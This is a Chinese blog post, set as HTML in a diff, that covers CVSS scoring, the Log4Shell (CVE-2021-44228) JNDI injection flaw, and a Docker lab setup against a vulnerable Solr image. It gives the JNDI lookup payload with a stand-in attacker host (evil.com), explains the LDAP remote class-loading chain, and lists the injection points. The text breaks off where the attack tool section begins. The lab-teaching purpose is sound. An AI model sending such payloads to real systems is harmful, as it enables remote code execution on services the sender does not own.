@@ -1,0 +1,923 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介 | choco</title><meta name="author" content="Teaaa"><meta name="copyright" content="Teaaa"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="CONTENT CVSS 介绍 Apache Log4j2 JNDI 注入漏洞介绍 Docker 搭建  Log4j2 靶场 含 Nginx 反代 添加自定义日志字段 Bind mount 挂载实现日志存储    简介大家常说的 Log4j2 漏洞一般指 Log4Shell，即 CVE‑2021‑44228，是 2021 年底爆发、CVSS 满分 10 的高危远程代码执行漏洞；后续还有几个配套漏洞">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介">
+<meta property="og:url" content="http://example.com/Log4j2/index.html">
+<meta property="og:site_name" content="choco">
+<meta property="og:description" content="CONTENT CVSS 介绍 Apache Log4j2 JNDI 注入漏洞介绍 Docker 搭建  Log4j2 靶场 含 Nginx 反代 添加自定义日志字段 Bind mount 挂载实现日志存储    简介大家常说的 Log4j2 漏洞一般指 Log4Shell，即 CVE‑2021‑44228，是 2021 年底爆发、CVSS 满分 10 的高危远程代码执行漏洞；后续还有几个配套漏洞">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/img/head.jpg">
+<meta property="article:published_time" content="2026-12-12T13:29:57.807Z">
+<meta property="article:modified_time" content="2026-12-12T14:22:01.975Z">
+<meta property="article:author" content="Teaaa">
+<meta property="article:tag" content="日志分析">
+<meta property="article:tag" content="CVE">
+<meta property="article:tag" content="端口">
+<meta property="article:tag" content="Docker">
+<meta property="article:tag" content="Nginx">
+<meta property="article:tag" content="CVSS">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/head.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介",
+  "url": "http://example.com/Log4j2/",
+  "image": "http://example.com/img/head.jpg",
+  "datePublished": "2026-12-12T13:29:57.807Z",
+  "dateModified": "2026-12-12T14:22:01.975Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Teaaa",
+      "url": "http://www.baidu.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/nailong.jpg"><link rel="canonical" href="http://example.com/Log4j2/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.7.1.260810"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        try {
+          const data = { value }
+
+          if (ttl != null) {
+            data.expiry = Date.now() + ttl * 86400000
+          }
+
+          localStorage.setItem(key, JSON.stringify(data))
+        } catch (e) {
+          console.error(e)
+        }
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":-1,"unescape":false,"pagination":{"enable":true,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":true},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>
+  /* 明亮模式 */
+  #body-wrap #recent-posts > .recent-post-item,
+  #body-wrap .recent-post-item,
+  #body-wrap #aside-content .card-widget,
+  #body-wrap .layout > div:first-child:not(.recent-posts),
+  #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  #body-wrap #pagination .page-number:not(.current),
+  #body-wrap #pagination .extend {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(2px);
+      -webkit-backdrop-filter: blur(2px);
+      border: 1px solid rgba(255, 255, 255, 0.85);
+      box-shadow: 0 8px 16px -4px rgba(138, 138, 138, 0.15);
+      transition: background 0.3s ease, border 0.3s ease, box-shadow 0.3s ease;
+  }
+  #body-wrap #pagination .page-number:not(.current):hover,
+  #body-wrap #pagination .extend:hover {
+      background: #ff7142d2;
+      border-color: #ff7142d2;
+      color: #fff;
+  }
+  /* 夜间模式 */
+  html[data-theme="dark"] #body-wrap #recent-posts > .recent-post-item,
+  html[data-theme="dark"] #body-wrap .recent-post-item,
+  html[data-theme="dark"] #body-wrap #aside-content .card-widget,
+  html[data-theme="dark"] #body-wrap .layout > div:first-child:not(.recent-posts),
+  html[data-theme="dark"] #body-wrap #nav .menus_items .menus_item .menus_item_child,
+  html[data-theme="dark"] #body-wrap #pagination .page-number:not(.current),
+  html[data-theme="dark"] #body-wrap #pagination .extend {
+      background: rgba(30, 30, 30, 0.6);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      box-shadow: 0 8px 16px -4px rgba(0, 0, 0, 0.2);
+  }
+  /*亮色模式强制文字颜色*/
+  .recent-post-item .article-title{
+    color:#111 !important;
+  }
+  .recent-post-item .article-meta-wrap,
+  .recent-post-item .content{
+      color:#222 !important;
+  }
+  /*夜间模式文字颜色*/
+  html[data-theme="dark"] .recent-post-item .article-title{
+    color:#f1f1f1 !important;
+  }
+  html[data-theme="dark"] .recent-post-item .article-meta-wrap,
+  html[data-theme="dark"] .recent-post-item .content{
+    color:#dddddd !important;
+  }
+
+  code:not(pre > code) {
+    color: #c94848 !important;  /* 深紫：#7c3aed */
+  }
+
+  
+</style>
+<meta name="generator" content="Hexo 7.3.0"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/dahai.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">44</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background: transparent;"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/img/yuan.png" alt="Logo"><span class="site-name">choco</span></a><a class="nav-page-title" href="/"><span class="site-name">Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-user"></i><span> 关于</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fa fa-folder-open"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fa fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/links/"><i class="fa-fw fa fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" target="_blank" rel="noopener" href="http://www.baidu.com"><i class="fa-fw fa fa-circle"></i><span> 虫洞</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-12T13:29:57.807Z" title="发表于 2026-12-12 21:29:57">2026-12-12</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-12T14:22:01.975Z" title="更新于 2026-12-12 22:22:01">2026-12-12</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">6047</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>24 分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="CONTENT"><a href="#CONTENT" class="headerlink" title="CONTENT"></a>CONTENT</h2><ul>
+<li>CVSS 介绍</li>
+<li>Apache Log4j2 JNDI 注入漏洞介绍</li>
+<li>Docker 搭建  Log4j2 靶场<ul>
+<li>含 Nginx 反代</li>
+<li>添加自定义日志字段</li>
+<li>Bind mount 挂载实现日志存储</li>
+</ul>
+</li>
+</ul>
+<h2 id="简介"><a href="#简介" class="headerlink" title="简介"></a>简介</h2><p>大家常说的 Log4j2 漏洞一般指 Log4Shell，即 CVE‑2021‑44228，是 2021 年底爆发、<strong>CVSS 满分 10</strong> 的高危远程代码执行漏洞；后续还有几个配套漏洞，需要区分开</p>
+<p>居然是满分的，这得看一看怎么个事，不过先介绍一下什么是 CVSS 评分？</p>
+<hr>
+<h1 id="CVSS-评分"><a href="#CVSS-评分" class="headerlink" title="CVSS 评分"></a>CVSS 评分</h1><p><strong>CVSS &#x3D; Common Vulnerability Scoring System，通用漏洞评分系统</strong>，由 FIRST 维护，是一套开源、厂商中立的标准框架，用来量化安全漏洞的严重程度，分值范围 0.0～10.0，10 分最严重</p>
+<p>它不是直接等于业务风险，只是漏洞本身严重度的参考指标；一般配合资产重要性、实际环境再做风险判断。</p>
+<h2 id="CVSS-版本历程"><a href="#CVSS-版本历程" class="headerlink" title="CVSS 版本历程"></a>CVSS 版本历程</h2><ul>
+<li>v2：低、中、高（已逐步不再给新 CVE 打分）</li>
+<li>v3.x：Low（0.1–3.9）、Medium（4.0–6.9）、High（7.0–8.9）、Critical（9.0–10.0）</li>
+<li>v4.0：新版，指标分组有调整（Base &#x2F; Threat &#x2F; Environmental &#x2F; Supplemental）</li>
+</ul>
+<h2 id="CVSS-评分指标"><a href="#CVSS-评分指标" class="headerlink" title="CVSS 评分指标"></a>CVSS 评分指标</h2><h3 id="CVSS-v3-1（日常最常用）"><a href="#CVSS-v3-1（日常最常用）" class="headerlink" title="CVSS v3.1（日常最常用）"></a>CVSS v3.1（日常最常用）</h3><p>分三大组：Base（基础）、Temporal（时间）、Environmental（环境）<a target="_blank" rel="noopener" href="https://nvd.nist.gov/vuln-metrics/cvss/v4-calculator?cveId=CVE-2024-7660&f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiI4ZDA2YWQ5NTVjODQxMDYyLTMwNjVjODM3ZjU2NGY5YjAifQ==&sourcNamee=cna@vuldb.com&version=4.0">NVD</a></p>
+<ul>
+<li><p><strong>Base（8 个，必填）</strong></p>
+<p><strong>可利用性：</strong></p>
+<ol>
+<li><strong>AV Attack Vector 攻击途径（N 网络 &#x2F; A 邻接 &#x2F; L 本地 &#x2F; P 物理）</strong></li>
+<li><strong>AC Attack Complexity 攻击复杂度（L 低 &#x2F; H 高）</strong></li>
+<li><strong>PR Privileges Required 所需权限（N 无 &#x2F; L 低 &#x2F; H 高）</strong></li>
+<li><strong>UI User Interaction 用户交互（N 不需要 &#x2F; R 需要）</strong></li>
+<li><strong>S Scope 范围（U 不变 &#x2F; C 改变，是否跨安全边界） 影响：</strong></li>
+<li><strong>C Confidentiality 机密性影响</strong></li>
+<li><strong>I Integrity 完整性影响</strong></li>
+<li><strong>A Availability 可用性影响（N &#x2F; L &#x2F; H）</strong></li>
+</ol>
+</li>
+<li><p>Temporal（可选，随时间变化）</p>
+<ul>
+<li>E Exploit Code Maturity 利用代码成熟度</li>
+<li>RL Remediation Level 修复等级</li>
+<li>RC Report Confidence 报告可信度</li>
+</ul>
+</li>
+<li><p>Environmental（可选，贴合自身业务）</p>
+<ul>
+<li>CR &#x2F; IR &#x2F; AR：机密、完整、可用性需求权重</li>
+<li>MAV、MAC、MPR、MUI、MS、MC、MI、MA：对应上面 Base 的修改版指标</li>
+</ul>
+</li>
+</ul>
+<h3 id="CVSS-v4-0（新版）"><a href="#CVSS-v4-0（新版）" class="headerlink" title="CVSS v4.0（新版）"></a>CVSS v4.0（新版）</h3><p>四组：Base、Threat、Environmental、Supplemental（补充指标不参与计分）</p>
+<ul>
+<li>Base 可利用性：AV、AC、AT（Attack Requirements）、PR、UI</li>
+<li>Base 影响：VC &#x2F; VI &#x2F; VA（漏洞组件本身）；SC &#x2F; SI &#x2F; SA（后续 &#x2F; 受牵连组件）</li>
+<li>Threat：E 利用成熟度</li>
+<li>Environmental：修改后的一组指标 + CR、IR、AR</li>
+<li>Supplemental：S、AU、R、V、RE、U 等辅助信息</li>
+</ul>
+<h3 id="CVSS-v2（旧版，不再给新-CVE-打分）"><a href="#CVSS-v2（旧版，不再给新-CVE-打分）" class="headerlink" title="CVSS v2（旧版，不再给新 CVE 打分）"></a>CVSS v2（旧版，不再给新 CVE 打分）</h3><ul>
+<li>Base：AV、AC、Au（Authentication 认证次数）、C、I、A</li>
+<li>Temporal：E、RL、RC</li>
+<li>Environmental：CDP、TD、CR、IR、AR</li>
+</ul>
+<h2 id="Log4Shell-评分拆解"><a href="#Log4Shell-评分拆解" class="headerlink" title="Log4Shell 评分拆解"></a>Log4Shell 评分拆解</h2><p>把 Log4Shell 的 CVSS 向量拆开逐字段看看，官方基础向量： <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H</code>，基础分 10.0：</p>
+<table>
+<thead>
+<tr>
+<th align="left">字段</th>
+<th align="left">值</th>
+<th align="left">含义</th>
+<th align="left">对应漏洞表现</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">AV</td>
+<td align="left">N</td>
+<td align="left">Attack Vector：Network，网络攻击</td>
+<td align="left">攻击者跨网络即可触发，不需要本地 &#x2F; 物理接触；只要可控日志内容（HTTP Header、参数等）就行。<a target="_blank" rel="noopener" href="https://www.first.org/cvss/v3.1/specification-document?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiIxN2NjMDFhZDFlMWM4YTUzLTI2YTVhYjdmYjUxNWEwMzEifQ==&ref=cve.news">FIRST</a></td>
+</tr>
+<tr>
+<td align="left">AC</td>
+<td align="left">L</td>
+<td align="left">Attack Complexity：Low，攻击复杂度低</td>
+<td align="left">利用条件简单，不需要复杂的前置绕过、时序、特殊环境依赖</td>
+</tr>
+<tr>
+<td align="left">PR</td>
+<td align="left">N</td>
+<td align="left">Privileges Required：None，无需权限</td>
+<td align="left">不需要先登录、拿到账号权限，未认证远程触发</td>
+</tr>
+<tr>
+<td align="left">UI</td>
+<td align="left">N</td>
+<td align="left">User Interaction：None，无需用户交互</td>
+<td align="left">不需要受害者点开链接、访问页面，程序自己打印日志就触发</td>
+</tr>
+<tr>
+<td align="left">S</td>
+<td align="left">C</td>
+<td align="left">Scope：Changed，范围改变</td>
+<td align="left">漏洞组件（Log4j 库）被攻陷后，可以跨安全边界影响其他组件，不局限于这个日志库本身</td>
+</tr>
+<tr>
+<td align="left">C</td>
+<td align="left">H</td>
+<td align="left">Confidentiality：High，机密性高影响</td>
+<td align="left">成功利用后攻击者可以大量读取敏感信息</td>
+</tr>
+<tr>
+<td align="left">I</td>
+<td align="left">H</td>
+<td align="left">Integrity：High，完整性高影响</td>
+<td align="left">可以任意修改文件、配置、数据</td>
+</tr>
+<tr>
+<td align="left">A</td>
+<td align="left">H</td>
+<td align="left">Availability：High，可用性高影响</td>
+<td align="left">可以让服务、主机宕机，破坏业务可用性</td>
+</tr>
+</tbody></table>
+<p>补充：有时还会带上时间指标 <code>E:H/RL:O/RC:C</code></p>
+<ul>
+<li><code>E:H</code>：Exploit Code Maturity：高，成熟利用代码公开</li>
+<li><code>RL:O</code>：Remediation Level：官方补丁已发布</li>
+<li><code>RC:C</code>：Report Confidence：确认存在，报告可信</li>
+</ul>
+<p>简单来说，原因就是：<strong>网上随便打、门槛低、不用登录、不用用户点一下，拿下之后还能跳出原有边界，机密、完整、可用性全部完全失守。</strong></p>
+<hr>
+<h1 id="Log4j2-漏洞介绍"><a href="#Log4j2-漏洞介绍" class="headerlink" title="Log4j2 漏洞介绍"></a>Log4j2 漏洞介绍</h1><h2 id="Apache-Log4j2-是什么"><a href="#Apache-Log4j2-是什么" class="headerlink" title="Apache Log4j2  是什么"></a>Apache Log4j2  是什么</h2><p>Apache Log4j2 是 Java 生态非常普及的日志库，被各类 Java 框架广泛地使用，可以在服务中记录日志消息，提供了多种方式来记录和处理日志数据，使开发人员可以轻松的生成和管理大量日志信息。</p>
+<p>它的前身是 Log4j，Log4j2 重新构建和设计了框架，可以认为两者是完全独立的两个日志组件，但是因为存在前身 Log4j，而且都是 Apache 下的项目，不管是 jar 包名称还是 package 名称，看起来都很相似。</p>
+<h2 id="Log4j2-的-Lookup"><a href="#Log4j2-的-Lookup" class="headerlink" title="Log4j2 的 Lookup"></a>Log4j2 的 Lookup</h2><p>它有一个 “消息查找替换（lookup substitution）” 功能（允许在日志配置和日志消息中动态插入变量值），支持 <code>$&#123;...&#125;</code> 语法解析变量，其中包含 JNDI 查找。JNDI 可以对接 LDAP、RMI 等服务，这就是攻击入口。漏洞只在 <code>log4j-core</code>，不是 log4net、log4cxx 等其他同名项目。</p>
+<blockquote>
+<p>语法解析变量格式类似<code>&quot;$&#123;type:var&#125;&quot;</code>，即可以实现对变量 var 的引用。type 可以是如下值：</p>
+<ol>
+<li>ctx：允许程序将数据存储在 Log4j <code>ThreadContext</code>Map 中，然后在日志输出过程中，查找其中的值。</li>
+<li>env：允许系统在全局文件（如 <code>/etc/profile</code>）或应用程序的启动脚本中配置环境变量，然后在日志输出过程中，查找这些变量。例如：<code>$&#123;env:USER&#125;</code>。</li>
+<li>java：允许查找 Java 环境配置信息。例如：<code>$&#123;java:version&#125;</code>。</li>
+<li>jndi：允许通过 JNDI 检索变量。</li>
+</ol>
+</blockquote>
+<p>这次漏洞就跟 JNDI 有关，我们接下来了解一下漏洞成因</p>
+<h2 id="核心原理"><a href="#核心原理" class="headerlink" title="核心原理"></a>核心原理</h2><p>CVE‑2021‑44228</p>
+<p>Log4j2 的 Lookup 查询服务未对解析内容进行严格的限制，造成 JNDI 不限可解析的名称。通过一些不安全或可允许远程代码执行的协议（服务）例如： <code>RMI:</code> 和 <code>LDAP:</code> </p>
+<blockquote>
+<h3 id="rmi-协议"><a href="#rmi-协议" class="headerlink" title="rmi: 协议"></a><code>rmi:</code> 协议</h3><ul>
+<li>RMI（Remote Method Invocation） 是 Java 提供的远程方法调用机制，允许一个 Java 虚拟机（JVM）调用另一个 JVM 上的对象方法。</li>
+<li>在 Log4j2 漏洞中，攻击者可以通过 <code>rmi:</code> <strong>协议指向一个恶意的 RMI 服务器</strong>，从而触发远程代码执行。</li>
+</ul>
+<h3 id="ldap-协议"><a href="#ldap-协议" class="headerlink" title="ldap: 协议"></a><code>ldap:</code> 协议</h3><ul>
+<li>LDAP（Lightweight Directory Access Protocol） 是一种用于访问目录服务的协议，常用于企业中的身份验证和资源管理。</li>
+<li>在 Log4j2 漏洞中，攻击者可以通过 <code>ldap:</code> 协议<strong>指向一个恶意的 LDAP 服务器</strong>，返回一个恶意类或序列化对象，从而触发远程代码执行。</li>
+</ul>
+</blockquote>
+<p>然后在可以控制日志内容的情况下，传入类似<code>$&#123;jndi:ldap://evil.com/xxx&#125;</code>的 Lookup 进行 JNDI 注入，通过远程加载类、本地实现 Gadget 链的方法，实现执行任意代码。</p>
+<blockquote>
+<p>远程类加载：限于低版本 JDK（ &lt; 8u191）；本地 Gadget 链：高版本 JDK 首选（ ≥ 8u191）</p>
+</blockquote>
+<h3 id="步骤如下（-LDAP-、远程加载类）："><a href="#步骤如下（-LDAP-、远程加载类）：" class="headerlink" title="步骤如下（ LDAP:、远程加载类）："></a>步骤如下（ <code>LDAP:</code>、远程加载类）：</h3><p>条件：攻击者可控的内容被 Log4j2 打印日志，且消息查找开启。</p>
+<ul>
+<li>攻击者传入类似 <code>$&#123;jndi:ldap://攻击者服务器/xxx&#125;</code> 字符串；</li>
+<li>Log4j 在写日志时解析这个占位，发起 JNDI 查询；</li>
+<li>目标 Java 去连接攻击者控制的 LDAP 服务；<ul>
+<li>LDAP 协议：去该地址下的 LDAP 服务中寻找名为 xxx 的资源，找到后将资源信息返回给组件，之后 Log4j2 组件就会下载下来，假如我们的 xxx 文件的一个恶意的 <code>.class</code> 文件，那就会执行里面的代码，从而造成注入</li>
+</ul>
+</li>
+<li>在旧版本、特定 JDK 环境下，可以加载远程类，最终实现<strong>远程代码执行</strong>，权限等于这个 Java 进程运行身份</li>
+</ul>
+<blockquote>
+<p> 常见传入点：HTTP 请求头（UA、Referer、XFF）、请求参数、表单、Cookie，<strong>只要会被日志输出</strong>就有可能触发，很多场景不需要登录认证。</p>
+</blockquote>
+<h2 id="影响版本"><a href="#影响版本" class="headerlink" title="影响版本"></a>影响版本</h2><ul>
+<li>受影响：<strong>2.0‑beta9 ～ 2.15.0</strong>（排除当时提前发布的安全分支：2.12.2、2.12.3、2.3.1）；</li>
+<li>2.15.0 默认关闭该行为，但修复不完全；</li>
+<li>2.16.0（Java 8）、2.12.2（Java 7）移除消息查找、禁用 JNDI 风险路径；后续还有 2.17.x 等进一步稳定版本；</li>
+<li>早期 Java 版本风险更高；高版本 JDK 本身对 JNDI 远程类加载有限制，但依然存在信息泄露、其他链路风险，不能只靠 JDK 防护</li>
+</ul>
+<hr>
+<h1 id="基础靶场搭建"><a href="#基础靶场搭建" class="headerlink" title="基础靶场搭建"></a>基础靶场搭建</h1><p>Vulhub 靶场有现成的，进入目录拉 Docker：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> vulhub/log4j/CVE-2021-44228/</span><br><span class="line">docker compose up -d</span><br><span class="line">docker ps --filter name=cve-2021-44228</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="环境判断"><a href="#环境判断" class="headerlink" title="环境判断"></a>环境判断</h2><p>再判断一下基础环境，用于决定利用方式：</p>
+<p><strong>JDK 版本：</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">docker <span class="built_in">exec</span> cve-2021-44228-solr-1 java -version</span><br><span class="line"><span class="comment"># 返回 1.8.0_102  → 低于 8u191，可直接 LDAP 远程类加载</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>Log4j2 版本：</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">docker <span class="built_in">exec</span> cve-2021-44228-solr-1 sh -c <span class="string">&#x27;ls /opt/solr/server/lib/ | grep log4j&#x27;</span></span><br><span class="line"><span class="comment"># 返回 log4j-core-2.14.1.jar</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>总结：</strong></p>
+<table>
+<thead>
+<tr>
+<th align="left">项</th>
+<th align="left">值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">镜像</td>
+<td align="left">vulhub&#x2F;solr:8.11.0</td>
+</tr>
+<tr>
+<td align="left">漏洞组件</td>
+<td align="left">Log4j 2.14.1（log4j-core-2.14.1.jar）</td>
+</tr>
+<tr>
+<td align="left">JDK</td>
+<td align="left">1.8.0_102（＜ 8u191，trustURLCodebase 仍为 true）</td>
+</tr>
+<tr>
+<td align="left">服务</td>
+<td align="left"><code>http://127.0.0.1:8983/solr/</code>（200）</td>
+</tr>
+<tr>
+<td align="left">容器 IP &#x2F; 网关</td>
+<td align="left">172.18.0.2 &#x2F; 172.18.0.1</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>因为 JDK 老，先走 <strong>LDAP 远程类加载</strong>这条路（不需 Gadget 链）</p>
+</blockquote>
+<h2 id="攻击链"><a href="#攻击链" class="headerlink" title="攻击链"></a>攻击链</h2><p>核心原理：Solr 把 <code>action</code> 参数写进 Log4j2 日志 → <code>$&#123;jndi:...&#125;</code> 被当作 lookup 解析 → 容器回连我们伪造的 LDAP → 返回 <code>javaNamingReference</code> → 容器下载并实例化 <code>Exploit.class</code> → 静态代码块执行。</p>
+<h3 id="方法一："><a href="#方法一：" class="headerlink" title="方法一："></a>方法一：</h3><p>最简单的攻击方法就是直接用 JNDI 注入工具，工具地址：</p>
